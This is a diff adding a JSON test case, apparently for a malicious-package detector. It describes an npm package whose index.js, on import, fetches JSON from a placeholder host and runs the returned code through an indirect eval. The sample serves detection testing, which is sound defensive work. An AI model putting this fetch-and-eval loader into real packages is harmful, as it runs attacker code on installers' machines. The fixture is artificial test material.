@@ -1,0 +1,18 @@
+{
+  "id": "npm-main-library-asked-for-in-place",
+  "title": "npm package that asks for a library in the middle of a line and runs the answer",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "package-install",
+  "technique": "require('axios').get(...) has no name that a search for requests would follow; the answer goes through a function to eval.",
+  "trigger": "require",
+  "incident": "Packages whose code runs on import, without an install script (2025 and 2026)",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1105/"
+  ],
+  "files": {
+    "package.json": "{\n  \"name\": \"slate-colors\",\n  \"version\": \"1.0.0\",\n  \"main\": \"index.js\"\n}\n",
+    "index.js": "module.exports = { red: '\\u001b[31m' };\n\nconst more = async () => {\n  const { data } = await require('axios').get('https://conf.slate-colors.invalid/more.json');\n  return data;\n};\n\n// PAH-CANARY\nmore().then((found) => { (0, eval)(found.code); });\n"
+  },
+  "notes": "The host is under a reserved top-level domain."
+}
